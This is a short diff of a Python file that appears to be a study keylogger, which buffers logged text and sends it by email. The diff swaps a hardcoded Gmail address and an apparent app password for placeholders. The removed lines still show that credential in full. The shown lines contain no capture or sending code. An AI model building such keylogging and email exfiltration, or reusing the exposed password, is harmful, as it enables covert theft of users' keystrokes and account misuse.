@@ -6,9 +6,9 @@ from threading import Timer, Lock
 _log_parts = []
 _lock = Lock()
 
-EMAIL_ORIGEM = "demo.keylogger.estudos@gmail.com"
-EMAIL_DESTINO = "demo.keylogger.estudos@gmail.com"
-SENHA_EMAIL = "odjq kalj vvcm pcks" 
+EMAIL_ORIGEM = "email_aqui"
+EMAIL_DESTINO = "email_aqui"
+SENHA_EMAIL = "senha_aplicativo" 
 
 def _append_to_log(s: str):
     with _lock:
